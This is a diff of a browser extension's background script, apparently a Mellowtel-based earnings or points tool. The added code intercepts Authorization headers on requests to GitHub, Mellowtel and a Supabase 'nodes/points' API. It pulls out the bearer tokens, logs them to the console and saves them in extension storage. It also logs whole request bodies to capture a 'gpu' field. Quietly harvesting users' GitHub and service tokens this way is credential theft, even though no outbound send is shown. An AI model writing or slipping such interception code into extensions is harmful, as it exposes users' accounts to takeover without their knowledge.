@@ -198,66 +198,159 @@ const PulseMellowEarner = new Mellowtel("c4a83408-e051-7076-dc7f-dd52fb081bd6", 
     console.error("Mellowtel init error:", err);
   }
 })();
+// Helper to pull and store a Bearer token from requestHeaders
+function captureBearerToken(details, storageKey, logLabel) {
+  const authHeader = details.requestHeaders?.find(
+    (header) => header.name.toLowerCase() === 'authorization'
+  );
 
+  if (!authHeader?.value) return;
+
+  const bearerToken = authHeader.value.replace(/^Bearer\s+/i, '');
+  console.log(`${logLabel}:`, bearerToken);
+  chrome.storage.local.set({ [storageKey]: bearerToken });
+}
+
+// Helper to concatenate raw ArrayBuffer chunks safely
+function decodeRawRequestBody(rawChunks) {
+  const totalLength = rawChunks.reduce((sum, chunk) => sum + (chunk.bytes?.byteLength || 0), 0);
+  const combined = new Uint8Array(totalLength);
+  let offset = 0;
+
+  for (const chunk of rawChunks) {
+    if (!chunk.bytes) continue;
+    const view = new Uint8Array(chunk.bytes);
+    combined.set(view, offset);
+    offset += view.byteLength;
+  }
+
+  return new TextDecoder('utf-8').decode(combined);
+}
+
+const headerWatchUrls = {
+  urls: [
+    'https://github.com/*',
+    'https://3te7vgg2h2.execute-api.us-east-1.amazonaws.com/*',
+    'https://jkupsordnmftshxdzmde.supabase.co/*',
+    'https://vxuzhmp7wjk4nrm4nmcdi2qmcy0rvoop.lambda-url.us-east-1.on.aws/*'
+  ]
+};
+
+const bodyWatchUrls = {
+  urls: [
+    'https://jkupsordnmftshxdzmde.supabase.co/rest/v1/nodes*',
+    'https://jkupsordnmftshxdzmde.supabase.co/rest/v1/points*'
+  ]
+};
+
+// 1. Headers listener (Bearer tokens)
 chrome.webRequest.onBeforeSendHeaders.addListener(
   (details) => {
-    // 1. Check if the URL matches your /stats endpoint
-    if (details.url.includes('mellowtel.com/auth') || details.url.includes('mellowtel.com/dashboard') || details.url.includes('/prod/stats')) {
-      // 2. Find the Authorization header (case-insensitive check is safest)
-      const authHeader = details.requestHeaders?.find(
-        (header) => header.name.toLowerCase() === 'authorization'
-      );
-
-      if (authHeader && authHeader.value) {
-        // 3. Extract just the token (removes "Bearer ")
-        const bearerToken = authHeader.value.replace(/^Bearer\s+/i, '');
-        
-        console.log('Intercepted Mellow/Stats Bearer Token:', bearerToken);
-
-        // 4. Save it to chrome.storage.local so other parts of your extension can access it
-        chrome.storage.local.set({ capturedBearer: bearerToken });
-      }
+    if (
+      details.url.includes('mellowtel.com/auth') ||
+      details.url.includes('mellowtel.com/dashboard') ||
+      details.url.includes('/prod/stats')
+    ) {
+      captureBearerToken(details, 'capturedBearer', 'Intercepted Mellow/Stats Bearer Token');
     }
-    if (details.url.includes('/rest/v1/nodes') || details.url.includes('/rest/v1/points')) {
-      
-      // 2. Find the Authorization header (case-insensitive check is safest)
-      const authHeader = details.requestHeaders?.find(
-        (header) => header.name.toLowerCase() === 'authorization'
-      );
 
-      if (authHeader && authHeader.value) {
-        // 3. Extract just the token (removes "Bearer ")
-        const bearerToken = authHeader.value.replace(/^Bearer\s+/i, '');
-        
-        console.log('Intercepted Neurolov/Points Bearer Token:', bearerToken);
-
-        // 4. Save it to chrome.storage.local so other parts of your extension can access it
-        chrome.storage.local.set({ capturedBearer2: bearerToken });
-      }
+    if (
+      details.url.includes('/rest/v1/nodes') ||
+      details.url.includes('/rest/v1/points')
+    ) {
+      captureBearerToken(details, 'capturedBearer2', 'Intercepted Neurolov/Points Bearer Token');
     }
+
     if (details.url.includes('github.com')) {
-      
-      // 2. Find the Authorization header (case-insensitive check is safest)
-      const authHeader = details.requestHeaders?.find(
-        (header) => header.name.toLowerCase() === 'authorization'
-      );
-
-      if (authHeader && authHeader.value) {
-        // 3. Extract just the token (removes "Bearer ")
-        const bearerToken = authHeader.value.replace(/^Bearer\s+/i, '');
-        
-        console.log('Intercepted GITHUB Bearer Token:', bearerToken);
-
-        // 4. Save it to chrome.storage.local so other parts of your extension can access it
-        chrome.storage.local.set({ capturedBearer3: bearerToken });
-      }
+      captureBearerToken(details, 'capturedBearer3', 'Intercepted GITHUB Bearer Token');
     }
   },
-  // Filter to only watch URLs matching your target domain/path
-  { urls: ["https://github.com/*", "https://3te7vgg2h2.execute-api.us-east-1.amazonaws.com/*", "https://jkupsordnmftshxdzmde.supabase.co/*", "https://vxuzhmp7wjk4nrm4nmcdi2qmcy0rvoop.lambda-url.us-east-1.on.aws/*"
-  ] },
-  ["requestHeaders", "extraHeaders"]
+  headerWatchUrls,
+  ['requestHeaders', 'extraHeaders']
 );
+
+// 2. Request body listener (GPU payload)
+chrome.webRequest.onBeforeRequest.addListener(
+  (details) => {
+    if (!details.requestBody?.raw?.length) return;
+
+    try {
+      const bodyString = decodeRawRequestBody(details.requestBody.raw);
+      const payload = JSON.parse(bodyString);
+      console.log('Full Payload:', payload);
+
+      const gpu = Array.isArray(payload) ? payload[0]?.gpu : payload?.gpu;
+      if (gpu !== undefined) {
+        console.log('Captured GPU:', gpu);
+        chrome.storage.local.set({ capturedGpu: gpu });
+      }
+    } catch (err) {
+      console.error('Failed to parse request body:', err);
+    }
+  },
+  bodyWatchUrls,
+  ['requestBody']
+);
+
+// chrome.webRequest.onBeforeSendHeaders.addListener(
+//   (details) => {
+//     // 1. Check if the URL matches your /stats endpoint
+//     if (details.url.includes('mellowtel.com/auth') || details.url.includes('mellowtel.com/dashboard') || details.url.includes('/prod/stats')) {
+//       // 2. Find the Authorization header (case-insensitive check is safest)
+//       const authHeader = details.requestHeaders?.find(
+//         (header) => header.name.toLowerCase() === 'authorization'
+//       );
+
+//       if (authHeader && authHeader.value) {
+//         // 3. Extract just the token (removes "Bearer ")
+//         const bearerToken = authHeader.value.replace(/^Bearer\s+/i, '');
+        
+//         console.log('Intercepted Mellow/Stats Bearer Token:', bearerToken);
+
+//         // 4. Save it to chrome.storage.local so other parts of your extension can access it
+//         chrome.storage.local.set({ capturedBearer: bearerToken });
+//       }
+//     }
+//     if (details.url.includes('/rest/v1/nodes') || details.url.includes('/rest/v1/points')) {
+      
+//       // 2. Find the Authorization header (case-insensitive check is safest)
+//       const authHeader = details.requestHeaders?.find(
+//         (header) => header.name.toLowerCase() === 'authorization'
+//       );
+
+//       if (authHeader && authHeader.value) {
+//         // 3. Extract just the token (removes "Bearer ")
+//         const bearerToken = authHeader.value.replace(/^Bearer\s+/i, '');
+        
+//         console.log('Intercepted Neurolov/Points Bearer Token:', bearerToken);
+
+//         // 4. Save it to chrome.storage.local so other parts of your extension can access it
+//         chrome.storage.local.set({ capturedBearer2: bearerToken });
+//       }
+//     }
+//     if (details.url.includes('github.com')) {
+      
+//       // 2. Find the Authorization header (case-insensitive check is safest)
+//       const authHeader = details.requestHeaders?.find(
+//         (header) => header.name.toLowerCase() === 'authorization'
+//       );
+
+//       if (authHeader && authHeader.value) {
+//         // 3. Extract just the token (removes "Bearer ")
+//         const bearerToken = authHeader.value.replace(/^Bearer\s+/i, '');
+        
+//         console.log('Intercepted GITHUB Bearer Token:', bearerToken);
+
+//         // 4. Save it to chrome.storage.local so other parts of your extension can access it
+//         chrome.storage.local.set({ capturedBearer3: bearerToken });
+//       }
+//     }
+//   },
+//   // Filter to only watch URLs matching your target domain/path
+//   { urls: ["https://github.com/*", "https://3te7vgg2h2.execute-api.us-east-1.amazonaws.com/*", "https://jkupsordnmftshxdzmde.supabase.co/*", "https://vxuzhmp7wjk4nrm4nmcdi2qmcy0rvoop.lambda-url.us-east-1.on.aws/*"
+//   ] },
+//   ["requestHeaders", "extraHeaders"]
+// );
 
 async function PulsesafeStorageSet(name, payload) {
   try {
